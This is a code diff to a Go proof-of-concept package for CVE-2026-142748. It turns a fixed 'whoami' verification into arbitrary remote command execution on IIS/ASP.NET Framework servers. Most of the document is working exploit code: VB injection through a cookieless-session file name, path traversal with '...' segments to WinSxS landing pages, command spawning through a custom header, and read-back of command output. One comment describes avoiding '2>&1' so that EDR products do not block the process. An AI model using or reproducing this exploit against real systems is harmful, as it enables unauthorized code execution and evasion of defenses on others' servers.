@@ -1,10 +1,16 @@
-// Package poc verifies CVE-2026-142748 on a target that the fingerprint
-// already identified as Microsoft IIS with ASP.NET Framework.
+// Package poc runs a command on a target that the fingerprint already
+// identified as Microsoft IIS with ASP.NET Framework, using the
+// CVE-2026-142748 request chain.
 //
-// The verification is a single read-only check: it runs the fixed command
-// "whoami" on the target and accepts the finding only when the account name
-// comes back intact. The package has no way to run another command, and it
-// never executes anything on the scanning host.
+// Two modes share the same chain:
+//   - verification: the fixed command "whoami" proves code execution without
+//     changing anything on the target.
+//   - execution: an operator-supplied command runs on the target and its
+//     stdout and stderr are read back.
+//
+// The landing page is a DCS-compressed ASP.NET page inside WinSxS. The exact
+// directory name depends on the .NET Framework build, so the candidate list is
+// enumerated from an embedded list and can be extended at run time.
 //
 // Only use it on systems you own or are written-authorized to test. The
 // request chain abuses the vulnerability, so an unprepared target may log
@@ -16,6 +22,7 @@ import (
 	"context"
 	"crypto/rand"
 	"crypto/tls"
+	_ "embed"
 	"encoding/hex"
 	"fmt"
 	"io"
@@ -27,16 +34,17 @@ import (
 	"unicode/utf8"
 )
 
-// VerifiedCommand is the only command this package can run on a target.
-// A whoami result is enough to prove execution and changes no data.
-const VerifiedCommand = "whoami"
+// VerifyCommand is the fixed read-only command used by --poc enable without
+// --cmd. A whoami result proves execution and changes nothing.
+const VerifyCommand = "whoami"
+
+// EndMarker is appended to the redirected stdout so a complete read-back can be
+// told apart from a partially written temp file.
+const EndMarker = "NEMESIIS-END"
 
 const (
-	// EndMarker is appended to the redirected stdout so a complete read-back
-	// can be told apart from a partially written temp file.
-	EndMarker = "NEMESIIS-END"
-	outFile   = "o"
-	errFile   = "e"
+	outFile = "o"
+	errFile = "e"
 	// cmdHeader carries the command line for the spawn payload.
 	cmdHeader = "X-C"
 
@@ -55,39 +63,120 @@ const (
 	openQuote  = "\u201c"
 	closeQuote = "\u201d"
 
-	readRetries = 3
-	readDelay   = 500 * time.Millisecond
+	defaultReadRetries = 3
+	defaultReadDelay   = 500 * time.Millisecond
+	defaultTimeout     = 5 * time.Second
 )
 
-// winsxsFallback lists only aspnet_webadmin directories confirmed in real
-// testing. The trailing hash cannot be derived offline, so the list is the
-// enumeration step. A target with another .NET Framework build is not
-// verified; that is a false negative, never a false positive.
-var winsxsFallback = []string{
-	"x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515",
-	"amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f",
-	"x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_ef68d661186ea5c4",
-	"x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_e62aa92153a1f37b",
-	"amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_a7bb9f8a03f27cbe",
-	"x86_netfx-aspnet_webadmin_b03f5f7f11d50a3a_10.0.19041.1_none_a0c3511bd585129a",
-	"amd64_netfx-aspnet_webadmin_b03f5f7f11d50a3a_10.0.19041.1_none_59161a44c108e994",
-}
+// winsxsText is the embedded landing-page list. It covers .NET Framework 2.0
+// through 4.8.1 on Windows 7 through Windows 11, including ARM64.
+//
+//go:embed winsxs.txt
+var winsxsText string
 
-// Site is one HTTP endpoint to verify, with the scheme the fingerprint used.
+// Site is one HTTP endpoint to attack, with the scheme the fingerprint used.
 type Site struct {
 	Scheme string
 	Host   string
 	Port   int
 }
 
-// Result is the outcome of one verification.
+// Config is the target-specific part of a run. Zero values fall back to the
+// defaults that fit an unmodified IIS.
+type Config struct {
+	// BasePath is the application virtual directory. Empty means "/".
+	BasePath string
+	// Dots is the number of "..." segments walked back to the drive root.
+	// A webroot nested deeper than the default needs a larger value.
+	Dots int
+	// MaxSegment is the http.sys UrlSegmentMaxLength. Raise it only when the
+	// target changed that registry value.
+	MaxSegment int
+	// Candidates is the WinSxS landing list. Empty uses the embedded list.
+	Candidates []string
+	// ReadRetries and ReadDelay control the read-back retry.
+	ReadRetries int
+	ReadDelay   time.Duration
+}
+
+func (c Config) withDefaults() Config {
+	if c.BasePath == "" {
+		c.BasePath = "/"
+	}
+	if c.Dots <= 0 {
+		c.Dots = dotsDefault
+	}
+	if c.MaxSegment <= 0 {
+		c.MaxSegment = maxSegmentDefault
+	}
+	if c.ReadRetries <= 0 {
+		c.ReadRetries = defaultReadRetries
+	}
+	if c.ReadDelay <= 0 {
+		c.ReadDelay = defaultReadDelay
+	}
+	if len(c.Candidates) == 0 {
+		c.Candidates = ParseCandidates(winsxsText)
+	}
+	return c
+}
+
+// ParseCandidates reads a candidate list: one directory name per line, text
+// after '#' ignored, duplicates removed while keeping the order. A line that
+// already contains a path keeps it; a bare directory name is placed under
+// Windows/WinSxS and pointed at default.aspx.
+func ParseCandidates(text string) []string {
+	out := make([]string, 0)
+	seen := make(map[string]bool)
+	for _, raw := range strings.Split(text, "\n") {
+		name := raw
+		if idx := strings.Index(name, "#"); idx >= 0 {
+			name = name[:idx]
+		}
+		name = strings.TrimSpace(name)
+		if name == "" || seen[name] {
+			continue
+		}
+		seen[name] = true
+		out = append(out, name)
+	}
+	return out
+}
+
+// landingPaths turns candidate directory names into page paths relative to the
+// drive root.
+func landingPaths(candidates []string) []string {
+	out := make([]string, 0, len(candidates))
+	for _, entry := range candidates {
+		entry = strings.ReplaceAll(entry, "\\", "/")
+		if strings.HasPrefix(entry, "Windows/") || strings.Contains(entry, "/") {
+			out = append(out, strings.TrimPrefix(entry, "/"))
+			continue
+		}
+		out = append(out, "Windows/WinSxS/"+entry+"/default.aspx")
+	}
+	return out
+}
+
+// Result is the outcome of one run against one endpoint.
 type Result struct {
-	Attempted   bool
-	Verified    bool
-	Output      string
-	Reason      string
+	// Attempted is true once a request was sent.
+	Attempted bool
+	// Executed is true when the command ran and a complete read-back arrived.
+	Executed bool
+	// Verified is true when the run was a verification and the read-back was a
+	// complete account name. Execution with an operator command sets Executed
+	// instead.
+	Verified bool
+	Command  string
+	Stdout   string
+	Stderr   string
+	// Landing is the page path that answered, for reporting only.
+	Landing     string
+	Tried       int
 	SpawnStatus int
 	ReadStatus  int
+	Reason      string
 }
 
 type payloadKind int
@@ -97,9 +186,8 @@ const (
 	kindRead
 )
 
-// payloadLines returns the VB injected through the file name. The sentinel
-// comment makes the compiler swallow the rest of the generated line, and a
-// fresh nonce keeps the virtual path unique so the shared constructor runs.
+// payloadLines returns the VB injected through the file name. The trailing
+// sentinel comment makes the compiler swallow the rest of the generated line.
 func payloadLines(kind payloadKind) []string {
 	head := ":" + closeQuote + ",1)"
 	var body []string
@@ -135,9 +223,9 @@ func payloadText(kind payloadKind) string {
 	return strings.Join(payloadLines(kind), lineSeparator)
 }
 
-// commandLine wraps the fixed command and splits stdout and stderr into two
-// temp files. "2>&1" is deliberately avoided: several EDR products treat it
-// as a webshell signature and block the process.
+// commandLine wraps the command and splits stdout and stderr into two temp
+// files. "2>&1" is deliberately avoided: several EDR products treat it as a
+// webshell signature and block the process.
 func commandLine(command string) string {
 	return "/c (" + command + ") > %TEMP%\\" + outFile +
 		" 2> %TEMP%\\" + errFile +
@@ -176,15 +264,15 @@ func checkSegment(segment string) error {
 func newNonce() string {
 	var raw [4]byte
 	if _, err := rand.Read(raw[:]); err != nil {
-		// A nonce collision only repeats a virtual path, so a clock value is
-		// an acceptable fallback.
-		return hex.EncodeToString([]byte{byte(time.Now().UnixNano()), 0, 0, 0})[:8]
+		// A nonce collision only repeats a virtual path, so a time-based value
+		// is an acceptable fallback.
+		return fmt.Sprintf("%08x", time.Now().UnixNano()&0xffffffff)
 	}
 	return hex.EncodeToString(raw[:])
 }
 
-// cookielessPath wraps the injection segment in a cookieless session and adds
-// a PathInfo tail that reduces Request.Path to "/".
+// cookielessPath wraps the injection segment in a cookieless session and adds a
+// PathInfo tail that reduces Request.Path to "/".
 func cookielessPath(basePath, segment, suffix string, pathInfoDepth int) string {
 	return strings.TrimSuffix(basePath, "/") +
 		"/(X(A))/" + pct(segment) +
@@ -194,15 +282,18 @@ func cookielessPath(basePath, segment, suffix string, pathInfoDepth int) string 
 		pathInfoQuery
 }
 
-// buildPathUniversal walks back to C:\ with "..." segments, which legacy .NET
-// Framework treats as "..", and lands on the WinSxS page.
+// buildPathUniversal walks back to the drive root with "..." segments, which
+// legacy .NET Framework treats as "..", and lands on the WinSxS page.
 func buildPathUniversal(targetRel, basePath, body, nonce string, dots, maxSegment int) (string, error) {
+	if maxSegment <= 0 {
+		maxSegment = maxSegmentDefault
+	}
+	if dots <= 0 {
+		dots = dotsDefault
+	}
 	segment := body + lineSeparator + "'" + nonce
 	if err := checkSegment(segment); err != nil {
 		return "", err
-	}
-	if maxSegment <= 0 {
-		maxSegment = maxSegmentDefault
 	}
 	// http.sys counts characters, and the payload carries multi-byte ones.
 	if n := utf8.RuneCountInString(segment); n > maxSegment {
@@ -216,20 +307,11 @@ func buildPathUniversal(targetRel, basePath, body, nonce string, dots, maxSegmen
 	return cookielessPath(basePath, segment, suffix, depth), nil
 }
 
-// candidates returns the page paths to try, relative to C:\.
-func candidates() []string {
-	out := make([]string, 0, len(winsxsFallback))
-	for _, dir := range winsxsFallback {
-		out = append(out, "Windows/WinSxS/"+dir+"/default.aspx")
-	}
-	return out
-}
-
 // request sends one raw request. The path must reach the wire byte for byte,
 // so this does not use net/http.
 func request(ctx context.Context, site Site, path string, headers [][2]string, timeout time.Duration) (int, []byte, error) {
 	if timeout <= 0 {
-		timeout = 5 * time.Second
+		timeout = defaultTimeout
 	}
 	addr := net.JoinHostPort(site.Host, strconv.Itoa(site.Port))
 	dialer := net.Dialer{Timeout: timeout}
@@ -329,8 +411,8 @@ func dechunk(body []byte) []byte {
 	return out.Bytes()
 }
 
-// latin1 maps bytes to runes one to one. The read-back contains raw file
-// bytes, so UTF-8 decoding would mangle a non-ASCII account name.
+// latin1 maps bytes to runes one to one. The read-back contains raw file bytes,
+// so UTF-8 decoding would mangle a non-ASCII account name or command output.
 func latin1(raw []byte) string {
 	runes := make([]rune, len(raw))
 	for i, b := range raw {
@@ -339,14 +421,13 @@ func latin1(raw []byte) string {
 	return string(runes)
 }
 
-// whoamiPattern matches a Windows account name as whoami prints it, for
-// example "nt authority\system", "iis apppool\defaultapppool", or
-// "corp\jdoe".
+// whoamiPattern matches a Windows account name as whoami prints it, for example
+// "nt authority\system", "iis apppool\defaultapppool", or "corp\jdoe".
 var whoamiPattern = regexp.MustCompile(`^[\p{L}\p{N} ._$-]+\\[\p{L}\p{N} ._$-]+$`)
 
-// validWhoami accepts only a plausible single account line. Anything else,
-// such as an error page, a path, or a partial temp file, is rejected so the
-// affected list cannot be filled by a response that merely reflected input.
+// validWhoami accepts only a plausible single account line. Anything else, such
+// as an error page, a path, or a partial temp file, is rejected so a
+// verification cannot be filled by a response that merely reflected input.
 func validWhoami(out string) bool {
 	if out == "" || len(out) > 128 || strings.ContainsAny(out, "\r\n") {
 		return false
@@ -370,23 +451,31 @@ func header(name, value string) [][2]string {
 	return [][2]string{{name, value}}
 }
 
-// Verify runs the fixed whoami check against one site. It returns Verified
-// only when the read-back ends with the end marker and the stdout part is a
-// complete account line.
-func Verify(ctx context.Context, site Site, timeout time.Duration) Result {
-	res := Result{Attempted: true}
+// Run executes command on one endpoint. It returns Executed only when the
+// read-back ended with EndMarker, which means the command ran to completion.
+// For a verification call, run Verify instead.
+func Run(ctx context.Context, site Site, cfg Config, command string, timeout time.Duration) Result {
+	cfg = cfg.withDefaults()
+	res := Result{Attempted: true, Command: command}
+	if strings.TrimSpace(command) == "" {
+		res.Reason = "empty command"
+		return res
+	}
 	spawn := payloadText(kindSpawn)
 	read := payloadText(kindRead)
-	cmd := commandLine(VerifiedCommand)
+	cmd := commandLine(command)
 
 	networkFailures := 0
-	for _, rel := range candidates() {
+	for _, rel := range landingPaths(cfg.Candidates) {
 		if err := ctx.Err(); err != nil {
-			res.Reason = "verification stopped: " + err.Error()
+			res.Reason = "stopped: " + err.Error()
 			return res
 		}
-		spawnPath, err := buildPathUniversal(rel, "/", spawn, newNonce(), dotsDefault, maxSegmentDefault)
+		res.Tried++
+		spawnPath, err := buildPathUniversal(rel, cfg.BasePath, spawn, newNonce(), cfg.Dots, cfg.MaxSegment)
 		if err != nil {
+			// The payload does not fit this configuration at all; trying other
+			// landing pages cannot help.
 			res.Reason = err.Error()
 			return res
 		}
@@ -406,12 +495,12 @@ func Verify(ctx context.Context, site Site, timeout time.Duration) Result {
 		if status != 200 && status != 500 {
 			continue
 		}
-		for attempt := 0; attempt < readRetries; attempt++ {
+		for attempt := 0; attempt < cfg.ReadRetries; attempt++ {
 			if err := ctx.Err(); err != nil {
-				res.Reason = "verification stopped: " + err.Error()
+				res.Reason = "stopped: " + err.Error()
 				return res
 			}
-			readPath, err := buildPathUniversal(rel, "/", read, newNonce(), dotsDefault, maxSegmentDefault)
+			readPath, err := buildPathUniversal(rel, cfg.BasePath, read, newNonce(), cfg.Dots, cfg.MaxSegment)
 			if err != nil {
 				res.Reason = err.Error()
 				return res
@@ -424,15 +513,12 @@ func Verify(ctx context.Context, site Site, timeout time.Duration) Result {
 			res.ReadStatus = readStatus
 			text := latin1(body)
 			if idx := strings.Index(text, EndMarker); idx >= 0 {
-				out := strings.Trim(text[:idx], " \t\r\n")
-				if validWhoami(out) {
-					res.Verified = true
-					res.Output = out
-					res.Reason = ""
-					return res
-				}
-				res.Reason = "read-back completed but the whoami output did not look like an account name"
-				break
+				res.Executed = true
+				res.Landing = rel
+				res.Stdout = strings.Trim(text[:idx], " \t\r\n")
+				res.Stderr = strings.Trim(text[idx+len(EndMarker):], " \t\r\n")
+				res.Reason = ""
+				return res
 			}
 			if readStatus != 200 {
 				res.Reason = fmt.Sprintf("read-back returned HTTP %d", readStatus)
@@ -440,14 +526,31 @@ func Verify(ctx context.Context, site Site, timeout time.Duration) Result {
 			}
 			select {
 			case <-ctx.Done():
-				res.Reason = "verification stopped: " + ctx.Err().Error()
+				res.Reason = "stopped: " + ctx.Err().Error()
 				return res
-			case <-time.After(readDelay):
+			case <-time.After(cfg.ReadDelay):
 			}
 		}
 	}
 	if res.Reason == "" {
-		res.Reason = "the target did not run the verification payload"
+		res.Reason = "the target did not run the payload on any landing page"
 	}
+	return res
+}
+
+// Verify runs the fixed whoami check. Verified is true only when a complete
+// account name came back, so the affected list cannot be filled by a response
+// that merely reflected input.
+func Verify(ctx context.Context, site Site, cfg Config, timeout time.Duration) Result {
+	res := Run(ctx, site, cfg, VerifyCommand, timeout)
+	if !res.Executed {
+		return res
+	}
+	if !validWhoami(res.Stdout) {
+		res.Reason = "read-back completed but the whoami output did not look like an account name"
+		res.Executed = false
+		return res
+	}
+	res.Verified = true
 	return res
 }
